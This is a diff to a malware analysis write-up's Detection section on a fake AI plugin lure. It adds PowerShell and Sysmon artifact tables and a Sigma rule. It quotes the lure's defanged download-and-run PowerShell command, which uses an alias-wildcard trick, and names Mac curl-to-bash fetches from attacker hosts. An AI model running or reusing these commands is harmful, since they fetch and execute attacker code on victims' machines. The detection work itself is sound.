@@ -187,17 +187,70 @@ The hosts changed between November and December while the form of the copied Win
 
 ## Detection
 
-These rows come from the page, from the Windows script as run under stubs and the Mac script as read, and from the static read of papagey.exe. I observed none of them on a victim's computer. The write-up reports two of them on the infected one, the copied command in the PowerShell history and `session.log` under `%TEMP%`.
+These rows rest on the page, the Windows script as run under stubs, the Mac script as read and the static read of papagey.exe, and none was tested on recorded events of the attack. The write-up reports two of them on the infected computer, the copied command in the PowerShell history and `session.log` under `%TEMP%`.
 
-| Behaviour | Where to look | What it looks like |
-|---|---|---|
-| The copied command differs from the one on the page | The clipboard after pressing Copy, the page's `/api/install` answer | The page shows `&claude[.]com/plugin` or `echo claude[.]com/plugin`, and the clipboard receives `irm dev-gitools[.]pro\|&(gal -d *e-Ex*)` or a base64 line |
-| A downloaded script run from PowerShell | PowerShell script-block logging, where it is switched on | `irm dev-gitools[.]pro\|&(gal -d *e-Ex*)`, or the same pattern with `supportpromo[.]shop` from the November page |
-| The loader script fetched over plain HTTP | Proxy and DNS logs | `dev-gitools[.]pro`, with the archive under an `/aiplug/` path |
-| An archive unpacked and a program started from it | PowerShell script-block logging, process start records | Expand-Archive followed by Start-Process on papagey.exe, 840,192 bytes in the sandbox copy |
-| Files of the Windows script | The folders `%TEMP%` and `%LOCALAPPDATA%` | A folder with a random name under `%TEMP%` that holds `session.log`. The script makes a folder of the same name under `%LOCALAPPDATA%` and tries to remove it at the end, so that one may be gone. The sandbox run wrote `session.log`, and the write-up reports it too |
-| A script piped into bash on a Mac | Proxy and DNS logs, Terminal history | A base64 line that decodes to curl fetching from `appload19[.]tools` into bash, or `getpkg0[.]tools` from the November page |
-| A server name inside papagey.exe | File analysis, DNS logs | `tech-nano-plugins[.]net`, port 443, decoded from the program's strings and never seen in use |
+### Endpoint artifacts
+
+| Log | Event ID | Field | Value |
+|---|---|---|---|
+| PowerShell Operational, script block logging on | 4104 | `ScriptBlockText` | `irm dev-gitools[.]pro\|&(gal -d *e-Ex*)`, where `gal -d *e-Ex*` stays the same when the host changes |
+| PowerShell Operational, script block logging on | 4104 | `ScriptBlockText` | `Package Setup`, `Expand-Archive`, `Start-Process` and `Application started` in one script |
+| Sysmon | 11 | `Image`, `TargetFilename` | `powershell.exe` writing `session.log` into a folder with a random name under `%TEMP%` |
+| Sysmon | 11 | `Image`, `TargetFilename` | `powershell.exe` writing `papagey.exe` |
+| Sysmon | 1 | `Image` | `papagey.exe` |
+| Sysmon, set to record SHA-256 | 1 | `Hashes` | `bcb81eab0e6257d6b4b1e96ac961ed8017be94bd89766adf35eaceda12d2f274` |
+| Sysmon | 1 | `ParentImage`, `Image` | `papagey.exe` starting `dllhost.exe`, inferred from the strings of the program |
+| Terminal history of a Mac | none | Command | `echo` with a base64 text that goes into `base64` and decodes to `appload19[.]tools` or `getpkg0[.]tools` |
+
+### Network artifacts
+
+| Log | Event ID | Field | Value |
+|---|---|---|---|
+| Sysmon | 22 | `Image`, `QueryName` | `powershell.exe` asking for `dev-gitools[.]pro` or `supportpromo[.]shop` |
+| Web proxy | none | URL | `dev-gitools[.]pro` over plain HTTP, then a path on the same host that starts with `/aiplug/` |
+| Web proxy that reads encrypted traffic | none | URL | `/api/install` and then `/api/track` on one of the fake plugin page hosts listed under Indicators |
+| DNS server | none | Query name | `appload19[.]tools` or `getpkg0[.]tools`, asked for by a Mac |
+| Sysmon | 22 | `QueryName` | `tech-nano-plugins[.]net`, decoded from the program and never seen in use |
+
+### Sigma rules
+
+Downloaded Text Run Through a Wildcard Command Lookup, experimental, for the first endpoint row.
+
+```yaml
+title: Downloaded Text Run Through a Wildcard Command Lookup
+id: f79eb162-a46a-4c94-bb1b-785414cf26b8
+status: experimental
+description: |
+    A script block downloads with the REST download command of PowerShell and runs a command that it finds with a wildcard.
+    The wildcard can give the command that runs text, so the name of that command never appears.
+author: LOLHub
+date: 2026-12-26
+license: CC-BY-4.0
+tags:
+    - attack.execution
+    - attack.stealth
+    - attack.t1059.001
+    - attack.t1204.004
+    - attack.t1027.010
+    - lolhub.readme-paste-trap
+    - groundwork.windows-defender-cc-lure-repos
+    - groundwork.fake-ai-plugin-clickfix
+logsource:
+    product: windows
+    category: ps_script
+    definition: PowerShell script block logging must be switched on (event 4104)
+detection:
+    selection_lookup:
+        ScriptBlockText|re|i: '&\s*\(\s*(gcm|gal|Get-Command|Get-Alias)\s+(-[a-z]+\s+)?["'']?(i[nvokexprs-]*)?[*?][invokexprs*?-]*["'']?[\s)]'
+    selection_piped:
+        ScriptBlockText|re|i: '\b(irm|Invoke-RestMethod)\b[^;\r\n]*\|\s*&\s*\('
+    selection_first:
+        ScriptBlockText|re|i: '&\s*\([^)\r\n]*\)[^;|\r\n]*\b(irm|Invoke-RestMethod)\b'
+    condition: selection_lookup and (selection_piped or selection_first)
+falsepositives:
+    - Training, test and hunting scripts that hold this trick as text
+level: medium
+```
 
 ## Defense
 
